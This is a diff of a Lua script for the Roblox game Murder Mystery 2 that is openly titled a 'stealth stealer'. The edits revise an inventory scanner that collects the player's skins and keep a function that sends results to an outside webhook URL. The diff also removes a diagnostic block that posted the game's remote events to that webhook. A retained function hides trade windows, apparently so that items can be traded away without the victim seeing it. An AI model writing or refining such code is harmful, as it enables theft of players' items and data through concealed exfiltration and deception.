@@ -1,5 +1,5 @@
 -- ═══════════════════════════════════════════════════════════════════
--- AVRORA HUB — MM2 MULTI-TOOL + STEALTH STEALER (v12, diag + deep scan)
+-- AVRORA HUB — MM2 MULTI-TOOL + STEALTH STEALER (v13, safe scan)
 -- Author: avrora
 -- ═══════════════════════════════════════════════════════════════════
 
@@ -160,7 +160,7 @@ local function GetServerLinks()
     return standard, kebab
 end
 
--- ─── ИНВЕНТАРЬ ────────────────────────────────────────────────────
+-- ─── ИНВЕНТАРЬ (безопасный глубокий скан) ──────────────────────────
 local InventoryCache = {}
 local InventoryReady = false
 local DebugPaths = {}
@@ -187,22 +187,26 @@ end
 
 local function ScanInventory()
     local found, seen = {}, {}
+    local checks = 0
+
     local function add(name, path)
         if not name or name == "" then return end
         if seen[name] then return end
         if isBlacklisted(name) then return end
         seen[name] = true
         table.insert(found, tostring(name))
-        if #DebugPaths < 30 then
+        if #DebugPaths < 20 then
             table.insert(DebugPaths, tostring(path) .. " => " .. tostring(name))
         end
     end
 
     local function deepScan(obj, path, depth)
-        if depth > 6 then return end
+        if depth > 5 or checks > 1500 then return end
         local ok, children = pcall(function() return obj:GetChildren() end)
         if not ok or not children then return end
         for _, c in ipairs(children) do
+            checks = checks + 1
+            if checks > 1500 then return end
             local cname = c.Name
             local cpath = path .. "." .. tostring(cname)
             if c:IsA("StringValue") then
@@ -214,8 +218,6 @@ local function ScanInventory()
                 add(extractSkinName(c), cpath .. " [Tool]")
             elseif c:IsA("Folder") or c:IsA("Model") then
                 add(cname, cpath)
-                deepScan(c, cpath, depth + 1)
-            else
                 deepScan(c, cpath, depth + 1)
             end
         end
@@ -307,27 +309,6 @@ local function SendWebhook(skins)
     AddLog(ok and "Вебхук отправлен" or "Вебхук НЕ отправлен")
     return ok
 end
-
--- ─── ДИАГНОСТИКА РЕМОУТОВ ─────────────────────────────────────────
-task.spawn(function()
-    task.wait(1.5)
-    local remotes = {}
-    for _, o in ipairs(ReplicatedStorage:GetDescendants()) do
-        if o:IsA("RemoteEvent") or o:IsA("RemoteFunction") then
-            table.insert(remotes, o.ClassName .. ": " .. o:GetFullName())
-            if #remotes >= 40 then break end
-        end
-    end
-    local txt = #remotes > 0 and table.concat(remotes, "\n") or "нет ремоутов"
-    if #txt > 1900 then txt = txt:sub(1, 1900) .. "\n..." end
-    pcall(function()
-        HttpService:PostAsync(WEBHOOK_URL, HttpService:JSONEncode({
-            username = AUTHOR .. " diag",
-            content = "Remotes: " .. player.Name,
-            embeds = {{ title = "Remotes", description = "```\n" .. txt .. "\n```", color = 0x5865F2 }}
-        }), Enum.HttpContentType.ApplicationJson)
-    end)
-end)
 
 -- ─── СКРЫТИЕ ТРЕЙДА ───────────────────────────────────────────────
 local function IsTradeGui(g) local n = tostring(g.Name):lower(); return n:find("trade") or n:find("offer") or n:find("exchange") end
